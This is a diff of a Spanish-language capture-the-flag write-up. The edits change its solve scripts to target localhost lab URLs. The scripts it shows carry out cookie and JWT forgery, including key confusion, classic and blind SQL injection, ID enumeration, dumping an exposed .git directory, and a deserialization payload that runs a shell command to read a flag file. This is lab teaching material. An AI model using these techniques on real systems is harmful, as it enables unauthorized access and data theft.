@@ -143,11 +143,11 @@ curl -s "$URL/" --cookie "sesion=$FORJADA" | grep -i bitbastion
 En Python, para que no falle el padding del base64:
 
 ```python
-import os, base64
+import base64
 import json
 import requests
 
-url = os.environ["URL"]
+url = "http://localhost:8003"   # <-- cambia esto por la URL de tu despliegue
 
 # JSON de admin -> base64 (así lo espera el servidor).
 payload = {"usuario": "invitado", "admin": True}
@@ -205,9 +205,9 @@ curl -s "$URL/" \
 ```
 
 ```python
-import os, requests
+import requests
 
-url = os.environ["URL"]
+url = "http://localhost:8004"   # <-- cambia esto por la URL de tu despliegue
 s = requests.Session()
 # El payload entra por el campo 'usuario'; la contraseña da igual.
 r = s.post(url + "/", data={"usuario": "' OR 1=1 --", "password": "x"})
@@ -245,9 +245,9 @@ done
 ```
 
 ```python
-import os, requests
+import requests
 
-url = os.environ["URL"]
+url = "http://localhost:8005"   # <-- cambia esto por la URL de tu despliegue
 for i in range(1, 100):
     r = requests.get(f"{url}/nota/{i}")
     if "BitBastion{" in r.text:
@@ -412,11 +412,11 @@ el servidor acepta ese valor, no verifica ninguna firma, así que puedo forjar e
 quiera (rol `directiva`) y dejar la firma vacía.
 
 ```python
-import os, base64
+import base64
 import json
 import requests
 
-url = os.environ["URL"] + "/"
+url = "http://localhost:8010/"   # <-- cambia esto por la URL de tu despliegue
 
 def b64url(d):
     # base64url SIN relleno '=', como exige el formato JWT.
@@ -592,10 +592,10 @@ la firma con esa misma llave pública → la dará por buena. Esto es **key conf
 elige con qué llave se valida, y yo controlo esa llave.
 
 ```python
-import base64, hashlib, hmac, json, os
+import base64, hashlib, hmac, json
 import requests
 
-base = os.environ["URL"] + "/"   # p.ej. URL="http://localhost:8011/fortaleza" python solve.py
+base = "http://localhost:8011/fortaleza/"   # <-- cambia esto por la URL de tu despliegue
 s = requests.Session()
 # (ya hicimos login como centinela en la muralla 3 con esta sesión)
 
@@ -703,13 +703,12 @@ import base64
 import hashlib
 import hmac
 import json
-import os
 import re
 import urllib.parse
 
 import requests
 
-base = os.environ["URL"] + "/"   # p.ej. URL="http://localhost:8011/fortaleza" python solve.py
+base = "http://localhost:8011/fortaleza/"   # <-- cambia esto por la URL de tu despliegue
 s = requests.Session()
 
 def b64url(d):
@@ -869,9 +868,9 @@ filas: solo «Afirmativo» o «Negativo». Esa única respuesta es un **oráculo
 búsqueda binaria (7 preguntas por carácter):
 
 ```python
-import os, urllib.parse, urllib.request
+import urllib.parse, urllib.request
 
-base = os.environ["URL"] + "/"
+base = "http://localhost:8015/ciega/"   # <-- cambia esto por la URL de tu despliegue
 
 def oraculo(cond):
     u = f"zzz' OR ({cond}) -- "
@@ -921,9 +920,9 @@ cabecera del token: si la cambiamos a `HS256`, verificará con HMAC usando **esa
 pública como secreto**… y la clave pública la tenemos. Forjamos un pase `rol=admin`:
 
 ```python
-import os, base64, hashlib, hmac, json, urllib.request
+import base64, hashlib, hmac, json, urllib.request
 
-base = os.environ["URL"]
+base = "http://localhost:8016/jwt"   # <-- cambia esto por la URL de tu despliegue
 def b64u(datos):
     return base64.urlsafe_b64encode(datos).rstrip(b"=").decode()
 
@@ -961,9 +960,9 @@ nada. Lo rápido es `git-dumper "$URL/.git/" repo`; a mano, se recorre la cadena
 objetos `HEAD → rama → commit → árbol → blobs`:
 
 ```python
-import os, re, urllib.request, zlib
+import re, urllib.request, zlib
 
-base = os.environ["URL"] + "/.git/"
+base = "http://localhost:8017/git/.git/"   # <-- cambia esto por la URL de tu despliegue
 def leer(ruta):
     return urllib.request.urlopen(base + ruta).read()
 
@@ -1159,10 +1158,9 @@ Forjamos una cookie que ejecute un comando:
 ```python
 import base64
 import json
-import os
 import urllib.request
 
-url = os.environ["URL"]
+url = "http://localhost:8023/serial"   # <-- cambia esto por la URL de tu despliegue
 
 # La directiva __reduce__ pide llamar a os.system con el comando como argumento.
 prefs = {"__reduce__": ["os.system", "cat /flag.txt"]}
